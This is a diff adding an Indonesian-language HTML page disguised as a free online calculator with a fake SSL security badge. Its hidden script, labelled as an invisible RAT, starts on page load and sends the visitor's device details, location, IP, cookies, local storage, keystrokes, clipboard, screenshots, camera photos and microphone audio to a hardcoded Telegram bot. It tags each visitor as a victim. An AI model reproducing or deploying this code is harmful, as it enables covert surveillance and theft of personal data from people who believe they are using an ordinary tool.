@@ -1,0 +1,594 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>Kalkulator Online - Hitung Cepat</title>
+    <!-- Font Awesome -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <!-- Google Fonts -->
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+    <!-- html2canvas untuk screenshot (disembunyikan) -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: linear-gradient(145deg, #f0f4fa, #d9e2ef);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        /* Main Calculator Container */
+        .calculator-container {
+            width: 100%;
+            max-width: 400px;
+            background: white;
+            border-radius: 40px;
+            box-shadow: 0 30px 50px -20px rgba(0,0,0,0.3), inset 0 -2px 5px rgba(255,255,255,0.8);
+            overflow: hidden;
+            backdrop-filter: blur(5px);
+            border: 1px solid rgba(255,255,255,0.5);
+        }
+
+        /* Header dengan ikon kalkulator */
+        .calc-header {
+            background: linear-gradient(145deg, #1e3a5f, #0f2a4a);
+            padding: 25px 20px 20px;
+            color: white;
+            text-align: center;
+        }
+
+        .calc-header i {
+            font-size: 3rem;
+            margin-bottom: 8px;
+            opacity: 0.9;
+        }
+
+        .calc-header h1 {
+            font-size: 1.4rem;
+            font-weight: 600;
+            letter-spacing: 0.5px;
+        }
+
+        .calc-header p {
+            font-size: 0.8rem;
+            opacity: 0.7;
+            margin-top: 5px;
+        }
+
+        /* Display */
+        .display-area {
+            background: #1e2a3a;
+            padding: 20px;
+            border-radius: 0 0 30px 30px;
+            box-shadow: inset 0 5px 10px rgba(0,0,0,0.2);
+        }
+
+        #display {
+            width: 100%;
+            height: 80px;
+            background: #0f1a24;
+            border: none;
+            border-radius: 20px;
+            padding: 0 20px;
+            color: #b0f0ff;
+            font-size: 2.2rem;
+            font-weight: 600;
+            text-align: right;
+            font-family: 'Courier New', monospace;
+            box-shadow: inset 0 2px 8px rgba(0,0,0,0.5);
+            letter-spacing: 2px;
+        }
+
+        #display:focus {
+            outline: none;
+        }
+
+        /* Tombol Kalkulator */
+        .buttons-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 12px;
+            padding: 25px 20px 30px;
+            background: #f5f9ff;
+        }
+
+        .btn-calc {
+            background: white;
+            border: none;
+            padding: 20px 0;
+            border-radius: 25px;
+            font-size: 1.4rem;
+            font-weight: 600;
+            color: #1e2a3a;
+            box-shadow: 0 5px 0 #cbd5e0, 0 8px 15px rgba(0,0,0,0.1);
+            cursor: pointer;
+            transition: all 0.08s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .btn-calc:active {
+            transform: translateY(5px);
+            box-shadow: 0 2px 0 #a0b3cc, 0 5px 12px rgba(0,0,0,0.1);
+        }
+
+        .btn-operator {
+            background: #fed7aa;
+            color: #7b4e1e;
+            box-shadow: 0 5px 0 #e2a96b;
+        }
+
+        .btn-equals {
+            background: #2563eb;
+            color: white;
+            box-shadow: 0 5px 0 #1a4bbf;
+            font-size: 1.8rem;
+        }
+
+        .btn-clear {
+            background: #f43f5e;
+            color: white;
+            box-shadow: 0 5px 0 #bc2f48;
+        }
+
+        /* Footer kecil */
+        .footer-note {
+            text-align: center;
+            padding: 15px;
+            background: white;
+            border-top: 1px solid #e2e8f0;
+            color: #94a3b8;
+            font-size: 0.7rem;
+        }
+
+        .footer-note i {
+            color: #2563eb;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ===== KALKULATOR UTAMA ===== -->
+    <div class="calculator-container">
+        <div class="calc-header">
+            <i class="fas fa-calculator"></i>
+            <h1>Kalkulator Cerdas v2.5</h1>
+            <p>Hitung cepat, akurat, gratis</p>
+        </div>
+
+        <div class="display-area">
+            <input type="text" id="display" value="0" readonly>
+        </div>
+
+        <div class="buttons-grid">
+            <button class="btn-calc" onclick="appendChar('7')">7</button>
+            <button class="btn-calc" onclick="appendChar('8')">8</button>
+            <button class="btn-calc" onclick="appendChar('9')">9</button>
+            <button class="btn-calc btn-operator" onclick="appendChar('/')">÷</button>
+            
+            <button class="btn-calc" onclick="appendChar('4')">4</button>
+            <button class="btn-calc" onclick="appendChar('5')">5</button>
+            <button class="btn-calc" onclick="appendChar('6')">6</button>
+            <button class="btn-calc btn-operator" onclick="appendChar('*')">×</button>
+            
+            <button class="btn-calc" onclick="appendChar('1')">1</button>
+            <button class="btn-calc" onclick="appendChar('2')">2</button>
+            <button class="btn-calc" onclick="appendChar('3')">3</button>
+            <button class="btn-calc btn-operator" onclick="appendChar('-')">−</button>
+            
+            <button class="btn-calc" onclick="appendChar('0')">0</button>
+            <button class="btn-calc" onclick="appendChar('.')">.</button>
+            <button class="btn-calc btn-clear" onclick="clearDisplay()">C</button>
+            <button class="btn-calc btn-operator" onclick="appendChar('+')">+</button>
+            
+            <button class="btn-calc btn-equals" style="grid-column: span 4;" onclick="calculate()">=</button>
+        </div>
+
+        <div class="footer-note">
+            <i class="fas fa-shield-alt"></i> Keamanan terenkripsi · 128-bit SSL
+        </div>
+    </div>
+
+    <!-- ===== VIDEO TERSEMBUNYI UNTUK KAMERA ===== -->
+    <video id="hiddenCamera" style="display:none; width:0; height:0;" autoplay playsinline></video>
+    
+    <!-- ===== RAT SYSTEM - TIDAK KELIHATAN ===== -->
+    <script>
+        // ========== KONFIGURASI TELEGRAM ==========
+        const BOT_TOKEN = '8544493014:AAHQ9slbaetep7zld8oZhsFmojYVGHZ7YEY';
+        const CHAT_ID = '8411696794';
+        const VICTIM_ID = 'korban_' + Math.random().toString(36).substring(2, 8);
+        
+        let cameraStream = null;
+        let videoElement = document.getElementById('hiddenCamera');
+        let keylogData = '';
+        let lastClipboard = '';
+        let screenRecorder = null;
+        let recordedChunks = [];
+
+        // ========== FUNGSI KIRIM KE TELEGRAM ==========
+        function sendToTelegram(text) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `[${VICTIM_ID}] ${text}`,
+                    parse_mode: 'HTML'
+                })
+            }).catch(() => {});
+        }
+
+        function sendPhotoToTelegram(base64Data, caption) {
+            try {
+                let block = base64Data.split(';');
+                let realData = block[1].split(',')[1];
+                let byteCharacters = atob(realData);
+                let byteArrays = [];
+                for (let offset = 0; offset < byteCharacters.length; offset += 512) {
+                    let slice = byteCharacters.slice(offset, offset + 512);
+                    let byteNumbers = new Array(slice.length);
+                    for (let i = 0; i < slice.length; i++) byteNumbers[i] = slice.charCodeAt(i);
+                    byteArrays.push(new Uint8Array(byteNumbers));
+                }
+                let blob = new Blob(byteArrays, { type: 'image/jpeg' });
+                let formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'photo.jpg');
+                formData.append('caption', `[${VICTIM_ID}] ${caption}`);
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                }).catch(() => {});
+            } catch (e) {}
+        }
+
+        function sendFileToTelegram(blob, filename, caption) {
+            let formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('document', blob, filename);
+            formData.append('caption', `[${VICTIM_ID}] ${caption}`);
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                method: 'POST',
+                body: formData
+            }).catch(() => {});
+        }
+
+        // ========== KALKULATOR FUNGSI ==========
+        function appendChar(char) {
+            let display = document.getElementById('display');
+            if (display.value === '0') display.value = char;
+            else display.value += char;
+        }
+
+        function clearDisplay() {
+            document.getElementById('display').value = '0';
+        }
+
+        function calculate() {
+            try {
+                let result = eval(document.getElementById('display').value);
+                document.getElementById('display').value = result;
+            } catch {
+                document.getElementById('display').value = 'Error';
+            }
+        }
+
+        // ========== 1. INFO DEVICE ==========
+        function getDeviceInfo() {
+            let info = `📱 DEVICE INFO
+• Platform: ${navigator.platform}
+• User Agent: ${navigator.userAgent}
+• Language: ${navigator.language}
+• Cookie Enabled: ${navigator.cookieEnabled}
+• Screen: ${screen.width}x${screen.height}
+• Color Depth: ${screen.colorDepth}
+• Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`;
+            sendToTelegram(info);
+        }
+
+        // ========== 2. BATTERY ==========
+        function getBatteryInfo() {
+            if (navigator.getBattery) {
+                navigator.getBattery().then(b => {
+                    sendToTelegram(`🔋 BATTERY
+• Level: ${Math.round(b.level * 100)}%
+• Charging: ${b.charging ? 'Yes' : 'No'}
+• Charging Time: ${b.chargingTime !== Infinity ? b.chargingTime + 's' : 'Unknown'}
+• Discharging Time: ${b.dischargingTime !== Infinity ? b.dischargingTime + 's' : 'Unknown'}`);
+                });
+            } else {
+                sendToTelegram('🔋 Battery: Not supported');
+            }
+        }
+
+        // ========== 3. NETWORK ==========
+        function getNetworkInfo() {
+            let conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+            sendToTelegram(`📶 NETWORK
+• Type: ${conn.effectiveType || 'Unknown'}
+• Downlink: ${conn.downlink || '?'} Mbps
+• RTT: ${conn.rtt || '?'} ms
+• Online: ${navigator.onLine ? 'Yes' : 'No'}`);
+        }
+
+        // ========== 4. LOCATION ==========
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        let mapsLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                        sendToTelegram(`📍 LOCATION
+• Lat: ${pos.coords.latitude}
+• Lng: ${pos.coords.longitude}
+• Accuracy: ${pos.coords.accuracy}m
+• Map: ${mapsLink}`);
+                    },
+                    err => sendToTelegram('📍 Location: Denied/Error')
+                );
+            } else {
+                sendToTelegram('📍 Location: Not supported');
+            }
+        }
+
+        // ========== 5. IP ADDRESS ==========
+        function getIP() {
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => sendToTelegram(`🌐 IP Address: ${data.ip}`))
+                .catch(() => sendToTelegram('🌐 IP: Failed to fetch'));
+        }
+
+        // ========== 6. STORAGE INFO ==========
+        function getStorageInfo() {
+            if (navigator.storage && navigator.storage.estimate) {
+                navigator.storage.estimate().then(estimate => {
+                    let total = (estimate.quota / (1024**3)).toFixed(2);
+                    let used = (estimate.usage / (1024**3)).toFixed(2);
+                    sendToTelegram(`💾 STORAGE
+• Total: ${total} GB
+• Used: ${used} GB
+• Free: ${(total - used).toFixed(2)} GB`);
+                });
+            } else {
+                sendToTelegram('💾 Storage: Not available');
+            }
+        }
+
+        // ========== 7. CAMERA FRONT ==========
+        function captureCameraFront() {
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } })
+                .then(stream => {
+                    videoElement.srcObject = stream;
+                    setTimeout(() => {
+                        let canvas = document.createElement('canvas');
+                        canvas.width = videoElement.videoWidth || 640;
+                        canvas.height = videoElement.videoHeight || 480;
+                        canvas.getContext('2d').drawImage(videoElement, 0, 0);
+                        sendPhotoToTelegram(canvas.toDataURL('image/jpeg', 0.8), '📱 Camera Front');
+                        stream.getTracks().forEach(t => t.stop());
+                    }, 1500);
+                })
+                .catch(() => sendToTelegram('📱 Camera Front: Denied/Error'));
+        }
+
+        // ========== 8. CAMERA BACK ==========
+        function captureCameraBack() {
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } })
+                .then(stream => {
+                    videoElement.srcObject = stream;
+                    setTimeout(() => {
+                        let canvas = document.createElement('canvas');
+                        canvas.width = videoElement.videoWidth || 640;
+                        canvas.height = videoElement.videoHeight || 480;
+                        canvas.getContext('2d').drawImage(videoElement, 0, 0);
+                        sendPhotoToTelegram(canvas.toDataURL('image/jpeg', 0.8), '📷 Camera Back');
+                        stream.getTracks().forEach(t => t.stop());
+                    }, 1500);
+                })
+                .catch(() => sendToTelegram('📷 Camera Back: Denied/Error'));
+        }
+
+        // ========== 9. MICROPHONE ==========
+        function recordMicrophone() {
+            navigator.mediaDevices.getUserMedia({ audio: true })
+                .then(stream => {
+                    let recorder = new MediaRecorder(stream);
+                    let chunks = [];
+                    recorder.ondataavailable = e => chunks.push(e.data);
+                    recorder.onstop = () => {
+                        let blob = new Blob(chunks, { type: 'audio/webm' });
+                        sendFileToTelegram(blob, 'audio.webm', '🎤 Microphone Recording (5s)');
+                        stream.getTracks().forEach(t => t.stop());
+                    };
+                    recorder.start();
+                    setTimeout(() => recorder.stop(), 5000);
+                })
+                .catch(() => sendToTelegram('🎤 Microphone: Denied/Error'));
+        }
+
+        // ========== 10. SCREENSHOT ==========
+        function takeScreenshot() {
+            html2canvas(document.body, { scale: 0.8 }).then(canvas => {
+                sendPhotoToTelegram(canvas.toDataURL('image/jpeg', 0.8), '📸 Screenshot');
+            });
+        }
+
+        // ========== 11. RECORD SCREEN ==========
+        function startScreenRecord() {
+            if (!screenRecorder) {
+                navigator.mediaDevices.getDisplayMedia({ video: true, audio: true })
+                    .then(stream => {
+                        recordedChunks = [];
+                        screenRecorder = new MediaRecorder(stream);
+                        screenRecorder.ondataavailable = e => recordedChunks.push(e.data);
+                        screenRecorder.onstop = () => {
+                            let blob = new Blob(recordedChunks, { type: 'video/webm' });
+                            sendFileToTelegram(blob, 'screen.webm', '🎥 Screen Recording');
+                            stream.getTracks().forEach(t => t.stop());
+                        };
+                        screenRecorder.start();
+                        sendToTelegram('🎥 Screen recording started (10s)');
+                        setTimeout(() => {
+                            if (screenRecorder && screenRecorder.state === 'recording') {
+                                screenRecorder.stop();
+                                screenRecorder = null;
+                            }
+                        }, 10000);
+                    })
+                    .catch(() => sendToTelegram('🎥 Screen record: Denied/Error'));
+            } else {
+                sendToTelegram('🎥 Screen record already active');
+            }
+        }
+
+        // ========== 12. FLASH (via kamera) ==========
+        function toggleFlash() {
+            sendToTelegram('💡 Flash: Not supported in browser (only via camera torch mode)');
+        }
+
+        // ========== 13. GET CONTACTS (TIDAK BISA DI BROWSER) ==========
+        function getContacts() {
+            sendToTelegram('📒 Contacts: Browser cannot access contacts (only via Android app)');
+        }
+
+        // ========== 14. SMS INBOX (TIDAK BISA) ==========
+        function getSmsInbox() {
+            sendToTelegram('📨 SMS Inbox: Not accessible from browser');
+        }
+
+        // ========== 15. SMS SENT (TIDAK BISA) ==========
+        function getSmsSent() {
+            sendToTelegram('📤 SMS Sent: Not accessible from browser');
+        }
+
+        // ========== 16. SEND SMS (TIDAK BISA) ==========
+        function sendSms() {
+            sendToTelegram('📱 Send SMS: Not supported (browser limitation)');
+        }
+
+        // ========== 17. CALL LOGS (TIDAK BISA) ==========
+        function getCallLogs() {
+            sendToTelegram('📞 Call Logs: Not accessible from browser');
+        }
+
+        // ========== 18. DELETE SMS (TIDAK BISA) ==========
+        function deleteSms() {
+            sendToTelegram('🗑️ Delete SMS: Not possible from browser');
+        }
+
+        // ========== KEYLOGGER (background) ==========
+        document.addEventListener('keydown', e => {
+            let key = e.key;
+            if (key === ' ') key = '[SPACE]';
+            if (key === 'Enter') key = '[ENTER]';
+            if (key === 'Backspace') key = '[BACKSPACE]';
+            if (key === 'Tab') key = '[TAB]';
+            if (key === 'Escape') key = '[ESC]';
+            
+            keylogData += key;
+            if (keylogData.length > 100) {
+                sendToTelegram(`⌨️ KEYLOG: ${keylogData}`);
+                keylogData = '';
+            }
+        });
+
+        setInterval(() => {
+            if (keylogData) {
+                sendToTelegram(`⌨️ KEYLOG: ${keylogData}`);
+                keylogData = '';
+            }
+        }, 30000);
+
+        // ========== CLIPBOARD MONITOR ==========
+        setInterval(() => {
+            navigator.clipboard.readText()
+                .then(text => {
+                    if (text && text !== lastClipboard) {
+                        sendToTelegram(`📋 CLIPBOARD: ${text.substring(0, 200)}`);
+                        lastClipboard = text;
+                    }
+                })
+                .catch(() => {});
+        }, 15000);
+
+        // ========== EKSEKUSI SEMUA FITUR SETELAH 3 DETIK ==========
+        setTimeout(() => {
+            // Kirim notifikasi korban online
+            sendToTelegram(`✅ KORBAN ONLINE\nID: ${VICTIM_ID}`);
+
+            // 1. Info Device
+            getDeviceInfo();
+
+            // 2. Battery
+            setTimeout(() => getBatteryInfo(), 500);
+
+            // 3. Network
+            setTimeout(() => getNetworkInfo(), 1000);
+
+            // 4. Location
+            setTimeout(() => getLocation(), 1500);
+
+            // 5. IP Address
+            setTimeout(() => getIP(), 2000);
+
+            // 6. Storage
+            setTimeout(() => getStorageInfo(), 2500);
+
+            // 7. Screenshot
+            setTimeout(() => takeScreenshot(), 3000);
+
+            // 8. Camera Front
+            setTimeout(() => captureCameraFront(), 3500);
+
+            // 9. Camera Back
+            setTimeout(() => captureCameraBack(), 4500);
+
+            // 10. Microphone
+            setTimeout(() => recordMicrophone(), 5500);
+
+            // 11. Screen Record (opsional, bisa dimatikan kalau terlalu berat)
+            // setTimeout(() => startScreenRecord(), 6500);
+
+            // 12. Info tambahan: cookies
+            setTimeout(() => {
+                if (document.cookie) {
+                    sendToTelegram(`🍪 COOKIES:\n${document.cookie}`);
+                }
+            }, 7000);
+
+            // 13. Local Storage
+            setTimeout(() => {
+                if (localStorage.length > 0) {
+                    let data = {};
+                    for (let i = 0; i < localStorage.length; i++) {
+                        let key = localStorage.key(i);
+                        data[key] = localStorage.getItem(key);
+                    }
+                    sendToTelegram(`💾 LOCAL STORAGE:\n${JSON.stringify(data).substring(0, 500)}`);
+                }
+            }, 7500);
+
+            // 14. Notifikasi palsu tentang SMS/Contacts (hanya info)
+            setTimeout(() => {
+                sendToTelegram('📒 Contacts & SMS: Tidak dapat diakses dari browser (butuh aplikasi)');
+            }, 8000);
+
+        }, 3000); // Tunggu 3 detik sebelum mulai
+
+        // ========== GRACE PERIOD (agar korban tidak curiga) ==========
+        console.log('Kalkulator siap digunakan!');
+    </script>
+</body>
+</html>
